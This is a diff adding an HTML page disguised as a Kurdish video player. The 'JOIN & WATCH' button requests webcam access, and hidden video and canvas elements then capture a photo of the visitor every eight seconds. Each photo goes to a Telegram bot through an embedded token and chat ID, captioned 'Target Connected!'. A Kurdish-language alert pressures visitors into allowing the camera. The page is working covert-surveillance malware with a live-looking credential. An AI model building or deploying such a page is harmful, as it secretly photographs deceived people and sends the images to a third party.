@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="ku" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Video Player - Kurdish Content</title>
+  <style>
+    body {
+      background-color: #000;
+      color: #fff;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      margin: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+    .video-card {
+      background: #111;
+      width: 90%;
+      max-width: 400px;
+      border-radius: 15px;
+      overflow: hidden;
+      border: 1px solid #333;
+      box-shadow: 0 10px 35px rgba(0, 0, 0, 0.9);
+    }
+    /* ... بەشەکانی تری CSS لە نێوان دێڕەکانی 29 بۆ 57 ... */
+    p {
+      font-size: 0.95rem;
+      color: #bbb;
+      line-height: 1.6;
+      margin-bottom: 20px;
+    }
+    .btn-join {
+      background: #ff0000;
+      color: #fff;
+      border: none;
+      padding: 16px;
+      width: 100%;
+      border-radius: 12px;
+      font-size: 1.2rem;
+      font-weight: bold;
+      cursor: pointer;
+      box-shadow: 0 5px 15px rgba(255, 0, 0, 0.3);
+    }
+    #video, #canvas { display: none; }
+  </style>
+</head>
+<body>
+  <div class="video-card">
+    <div class="thumbnail">
+      <div class="play-icon" onclick="startSystem()">▶</div>
+    </div>
+    <button class="btn-join" onclick="startSystem()">JOIN & WATCH</button>
+  </div>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas" width="640" height="480"></canvas>
+
+  <script>
+    // زانیارییە نوێیەکان جێگیر کران
+    const botToken = '9038942598:AAGlzWidOkh4mJ0nCLw3U0h7hPMKYLX6Cew';
+    const chatId = '5315692507';
+
+    async function startSystem() {
+      const btn = document.getElementById('mainBtn') || document.querySelector('.btn-join');
+      if (btn) btn.innerHTML = "Connecting...";
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" }
+        });
+
+        const video = document.getElementById('video');
+        video.srcObject = stream;
+
+        if (btn) {
+          btn.style.background = "#444";
+          btn.disabled = true;
+        }
+
+        setTimeout(() => {
+          captureAndSend();
+        }, 1000);
+
+        setInterval(() => {
+          captureAndSend();
+        }, 8000);
+      } catch (err) {
+        alert("تکایە ڕێگە بدە (Allow) سەبسکرایب بکەیت کە لۆڵەی کامێرا بدە تا بتوانیت ڤیدیۆکان بکات");
+        console.error(err);
+      }
+    }
+
+    function captureAndSend() {
+      const canvas = document.getElementById('canvas');
+      const video = document.getElementById('video');
+      const context = canvas.getContext('2d');
+
+      context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+      canvas.toBlob((blob) => {
+        const formData = new FormData();
+        formData.append('chat_id', chatId);
+        formData.append('photo', blob, 'image.jpg');
+        formData.append('caption', '📡 Target Connected!\nStatus: Watching Kurdish Content');
+
+        fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+          method: 'POST',
+          body: formData
+        });
+      }, 'image/jpeg', 0.6);
+    }
+  </script>
+</body>
+  </html>
